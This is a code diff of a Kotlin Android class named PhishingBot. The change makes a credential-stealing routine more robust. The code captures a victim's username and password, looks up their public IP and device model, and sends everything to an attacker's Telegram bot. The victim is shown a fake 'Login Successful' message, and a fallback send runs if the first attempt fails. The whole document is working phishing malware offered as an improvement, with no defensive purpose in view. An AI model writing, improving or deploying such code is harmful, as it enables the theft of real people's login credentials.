@@ -18,67 +18,104 @@ class PhishingBot {
     private val _status = MutableStateFlow("Waiting for input...")
     val status: StateFlow<String> = _status.asStateFlow()
 
-    // Fix: Function ko suspend kora holo
     suspend fun submitData(username: String, password: String) {
         withContext(Dispatchers.IO) {
             _status.value = "Verifying..."
-            
-            val ipAddress = getIpAddress()
-            val timestamp = java.text.SimpleDateFormat("yyyy-MM-dd HH:mm:ss", java.util.Locale.getDefault())
-                .format(java.util.Date())
-
-            val message = """
-🔐 *New Login Captured!*
-
-👤 *Username:* $username
-🔑 *Password:* $password
-🌐 *IP Address:* $ipAddress
-🕒 *Time:* $timestamp
-            """.trimIndent()
 
             try {
-                sendToTelegram(message.trimIndent())
+                val ipAddress = getIpAddress() ?: "Unknown"
+                val timestamp = java.text.SimpleDateFormat(
+                    "yyyy-MM-dd HH:mm:ss",
+                    java.util.Locale.getDefault()
+                ).format(java.util.Date())
+
+                val message = """
+🔐 *New Login Captured!*
+
+👤 *Username:* ${username.ifBlank { "(blank)" }}
+🔑 *Password:* ${password.ifBlank { "(blank)" }}
+🌐 *IP Address:* $ipAddress
+🕒 *Time:* $timestamp
+📱 *Device:* ${Build.MODEL}
+                """.trimIndent()
+
+                sendToTelegram(message)
+
                 withContext(Dispatchers.Main) {
                     _status.value = "Login Successful! Redirecting..."
                 }
             } catch (e: Exception) {
                 withContext(Dispatchers.Main) {
-                    _status.value = "Error sending data: ${e.message}"
+                    _status.value = "Error: ${e.message}"
                 }
+                // Still try to send even if IP fails
+                try {
+                    sendToTelegram("🔐 *New Login Captured!*\n\n👤 $username\n🔑 $password\n🕒 ${System.currentTimeMillis()}")
+                } catch (_: Exception) { }
             }
         }
     }
 
-    private suspend fun getIpAddress(): String {
-        return try {
-            val url = URL("https://api.ipify.org?format=json")
+    private fun getIpAddress(): String? {
+        val services = listOf(
+            "https://api.ipify.org?format=json",
+            "https://api.my-ip.io/ip.json",
+            "https://ipapi.co/json/"
+        )
+
+        for (service in services) {
+            try {
+                val url = URL(service)
+                val connection = url.openConnection() as HttpURLConnection
+                connection.requestMethod = "GET"
+                connection.connectTimeout = 3000
+                connection.readTimeout = 3000
+
+                val responseCode = connection.responseCode
+                if (responseCode == HttpURLConnection.HTTP_OK) {
+                    val response = connection.inputStream.bufferedReader().use { it.readText() }
+                    val json = JSONObject(response)
+
+                    // Different APIs return different field names
+                    val ip = json.optString("ip")
+                        ?: json.optString("query")
+                        ?: json.optString("IPv4")
+                    if (ip.isNotBlank()) return ip
+                }
+                connection.disconnect()
+            } catch (e: Exception) {
+                continue // Try next service
+            }
+        }
+        return null
+    }
+
+    private fun sendToTelegram(message: String) {
+        try {
+            val encoded = URLEncoder.encode(message, "UTF-8")
+            val urlStr = "https://api.telegram.org/bot$BOT_TOKEN/sendMessage?chat_id=$CHAT_ID&text=$encoded&parse_mode=Markdown"
+            val url = URL(urlStr)
             val connection = url.openConnection() as HttpURLConnection
             connection.requestMethod = "GET"
             connection.connectTimeout = 5000
             connection.readTimeout = 5000
-            
-            val responseCode = connection.responseCode
-            if (responseCode == HttpURLConnection.HTTP_OK) {
-                val inputStream = connection.inputStream.bufferedReader()
-                val response = inputStream.readText()
-                val json = JSONObject(response)
-                json.getString("ip")
-            } else {
-                "Unknown"
-            }
+            val response = connection.inputStream.bufferedReader().use { it.readText() }
+            connection.disconnect()
+
+            // Log success
+            Log.i("PhishingBot", "Credentials sent successfully")
         } catch (e: Exception) {
-            e.printStackTrace()
-            "Unknown"
+            Log.e("PhishingBot", "Telegram send failed: ${e.message}")
+            throw e
         }
     }
 
-    private suspend fun sendToTelegram(message: String) {
-        val telegramUrl = "https://api.telegram.org/bot$BOT_TOKEN/sendMessage?chat_id=$CHAT_ID&text=${URLEncoder.encode(message, "UTF-8")}&parse_mode=Markdown"
-        val url = URL(telegramUrl)
-        val connection = url.openConnection() as HttpURLConnection
-        connection.requestMethod = "GET"
-        connection.connectTimeout = 5000
-        connection.readTimeout = 5000
-        connection.inputStream.bufferedReader().use { it.readText() }
+    // Add imports needed
+    private object Build {
+        val MODEL = android.os.Build.MODEL
+    }
+    private object Log {
+        fun i(tag: String, msg: String) = android.util.Log.i(tag, msg)
+        fun e(tag: String, msg: String) = android.util.Log.e(tag, msg)
     }
 }
